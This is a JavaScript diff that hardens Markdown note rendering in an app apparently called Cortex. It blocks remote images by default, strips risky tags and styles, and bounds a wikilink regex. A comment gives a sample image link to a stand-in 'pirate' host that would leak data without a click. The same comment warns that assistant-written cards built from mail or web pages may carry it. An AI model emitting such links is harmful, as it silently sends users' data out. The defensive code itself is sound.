@@ -19,7 +19,8 @@ function preprocess(body) {
   const stash = [];
   const keep = (s) => { stash.push(s); return `\u0000${stash.length - 1}\u0000`; };
   let out = body.replace(/(```|~~~)[\s\S]*?\1/g, keep).replace(/`[^`\n]+`/g, keep);
-  out = out.replace(/(!?)\[\[([^\]|#\n]+)(#[^\]|\n]*)?(\|[^\]\n]*)?\]\]/g, (_, bang, target, anchor, alias) => {
+  // bounded, and no « [ » in a target: a note full of « [[ » (synced from elsewhere) is read in linear time
+  out = out.replace(/(!?)\[\[([^[\]|#\n]{1,300})(#[^\]|\n]{0,300})?(\|[^\]\n]{0,300})?\]\]/g, (_, bang, target, anchor, alias) => {
     target = target.trim();
     if (bang) {
       if (IMG_EXT.test(target)) {
@@ -38,13 +39,84 @@ function preprocess(body) {
   return out.replace(/\u0000(\d+)\u0000/g, (_, i) => stash[i]);
 }
 const CALLOUT_ICONS = { note: 'ℹ', info: 'ℹ', tip: '💡', success: '✓', warning: '⚠', question: '?', danger: '⛔', bug: '🐞', example: '▸', quote: '❝', critical: '●', high: '●', medium: '●', low: '●' };
-function renderMarkdown(src) {
-  const { fm, body } = splitFrontmatter(src);
-  let html = marked.parse(preprocess(body));
-  html = DOMPurify.sanitize(html, { ADD_ATTR: ['data-target', 'data-tag', 'data-embed', 'data-anchor', 'data-local'] });
-  // parsed in an inert document (a <template>): nothing loads before neutralizeRemote of an assistant answer
+// What a note shows never loads anything from the internet by itself (public/safe-html.js), on the PC as on the
+// phone: a note can come from someone else (a shared or synced folder, a task or a card the assistant wrote after
+// reading a mail or a page), and ![](https://pirate/?d=…) would leak data without a click. Its web images become
+// a placeholder; « Afficher les images distantes de cette note » shows them, for that note, until Cortex is
+// closed (remoteShown), never by itself. The assistant's answers and its cards always stay blocked (no note).
+// No <style>, no <form>, no position:fixed/sticky/absolute nor z-index (a note drawn over the page), ids and
+// names prefixed (an id in a note never hides one of the page).
+const NOTE_PURIFY = { ADD_ATTR: ['data-target', 'data-tag', 'data-embed', 'data-anchor', 'data-local'], FORBID_TAGS: ['style', 'form'], SANITIZE_NAMED_PROPS: true };
+const remoteShown = new Set(); // ids of the notes whose web images the user asked to see, this session only
+const webImageViews = new WeakMap(); // element -> what draws it again once the images are allowed
+function onWebImagesShown(el, redraw) { webImageViews.set(el, redraw); }
+function safeStyles(root) {
+  root.querySelectorAll('[style]').forEach((el) => {
+    if (/^(fixed|sticky|absolute)$/i.test(el.style.position)) el.style.removeProperty('position');
+    el.style.removeProperty('z-index');
+    if (!el.getAttribute('style').trim()) el.removeAttribute('style');
+  });
+}
+// html: already cleaned by DOMPurify. Returns a <template> (an inert document: nothing loads while it is worked
+// on) whose content is safe to show. note: as for renderMarkdown.
+function noteFragment(html, note = null) {
   const tpl = document.createElement('template');
   tpl.innerHTML = html;
+  const web = []; // the web images' addresses, kept out of the HTML while it is neutralized
+  tpl.content.querySelectorAll('img').forEach((img) => {
+    img.removeAttribute('data-web-img');
+    const src = (img.getAttribute('src') || '').trim();
+    if (!/^https?:\/\//i.test(src)) return;
+    img.setAttribute('data-web-img', String(web.push(src) - 1));
+    img.removeAttribute('src');
+  });
+  tpl.innerHTML = neutralizeRemote(tpl.innerHTML);
+  const root = tpl.content;
+  const shown = note !== null && remoteShown.has(note);
+  let blocked = 0;
+  root.querySelectorAll('img[data-web-img], img[data-blocked-src], img[data-blocked-srcset]').forEach((img) => {
+    const url = web[Number(img.getAttribute('data-web-img'))];
+    img.removeAttribute('data-web-img');
+    if (shown && url && !img.hasAttribute('data-blocked-srcset')) {
+      img.setAttribute('src', url);
+      img.setAttribute('referrerpolicy', 'no-referrer');
+      return;
+    }
+    if (url) blocked++;
+    const ph = document.createElement('span');
+    ph.className = 'web-img-off';
+    ph.textContent = 'Image distante bloquée';
+    if (url) ph.title = url;
+    img.replaceWith(ph);
+  });
+  safeStyles(root);
+  // a web link opens in the browser, never in Cortex's window: an <area> of an image map like an <a>
+  root.querySelectorAll('a[href], area[href]').forEach((a) => {
+    if (/^https?:/i.test(a.getAttribute('href'))) { a.target = '_blank'; a.rel = 'noopener noreferrer'; } else if (a.localName === 'area') a.removeAttribute('href');
+  });
+  if (blocked && note !== null) {
+    const bar = document.createElement('div');
+    bar.className = 'web-img-bar';
+    bar.innerHTML = `<span>${blocked > 1 ? `${blocked} images d'Internet ne sont pas chargées` : 'Une image d\'Internet n\'est pas chargée'} : le site qui les donne saurait que tu lis cette note.</span><button class="btn" data-show-web="${esc(note)}">Afficher les images distantes de cette note</button>`;
+    root.prepend(bar);
+  }
+  return tpl;
+}
+document.addEventListener('click', (e) => {
+  const b = e.target.closest('[data-show-web]');
+  if (!b) return;
+  e.preventDefault();
+  remoteShown.add(b.dataset.showWeb);
+  for (let el = b.parentElement; el; el = el.parentElement) {
+    const redraw = webImageViews.get(el);
+    if (redraw) { redraw(); return; }
+  }
+});
+// note: the id of the note shown (its web images may then be allowed by a click); null for anything else
+// (an answer of the assistant, a card, a draft): web images always blocked
+function renderMarkdown(src, { note = null } = {}) {
+  const { fm, body } = splitFrontmatter(src);
+  const tpl = noteFragment(DOMPurify.sanitize(marked.parse(preprocess(body)), NOTE_PURIFY), note);
   const root = tpl.content;
   // callouts: > [!type] Title
   for (const bq of root.querySelectorAll('blockquote')) {
@@ -63,7 +135,6 @@ function renderMarkdown(src) {
   }
   root.querySelectorAll('input[type=checkbox]').forEach((cb, i) => { cb.removeAttribute('disabled'); cb.dataset.task = i; });
   root.querySelectorAll('pre').forEach((pre) => pre.insertAdjacentHTML('beforeend', '<button class="btn copy">copier</button>'));
-  root.querySelectorAll('a[href]').forEach((a) => { if (/^https?:/i.test(a.getAttribute('href'))) { a.target = '_blank'; a.rel = 'noopener noreferrer'; } });
   root.querySelectorAll('h1,h2,h3,h4,h5,h6').forEach((h) => { h.id = 'h-' + slug(h.textContent); });
   let props = '';
   if (fm && fm.length) props = `<table class="props-table">${fm.map(([k, v]) => `<tr><td>${esc(k)}</td><td>${esc(v.replace(/^\[|\]$/g, ''))}</td></tr>`).join('')}</table>`;
@@ -97,7 +168,8 @@ function fixLocalRefs(root, fromId) {
 function renderPreview() {
   if (!state.current) return;
   const el = $('#preview');
-  el.innerHTML = renderMarkdown($('#editor').value);
+  el.innerHTML = renderMarkdown($('#editor').value, { note: state.current.id });
+  onWebImagesShown(el, renderPreview);
   fixLocalRefs(el, state.current.id);
   fillEmbeds(el);
   renderOutline();
@@ -113,7 +185,7 @@ function fillEmbeds(el) {
         return;
       }
       const inner = splitFrontmatter(n.content).body.replace(/!\[\[[^\]]+\]\]/g, '');
-      box.innerHTML = `<div class="embed-title" data-target="${esc(n.id)}">↳ ${esc(n.id)}</div>` + DOMPurify.sanitize(marked.parse(preprocess(inner)), { ADD_ATTR: ['data-target', 'data-tag', 'data-local'] });
+      box.innerHTML = `<div class="embed-title" data-target="${esc(n.id)}">↳ ${esc(n.id)}</div>` + noteFragment(DOMPurify.sanitize(marked.parse(preprocess(inner)), NOTE_PURIFY)).innerHTML;
       fixLocalRefs(box, n.id);
     } catch { box.textContent = 'Note introuvable'; }
   });
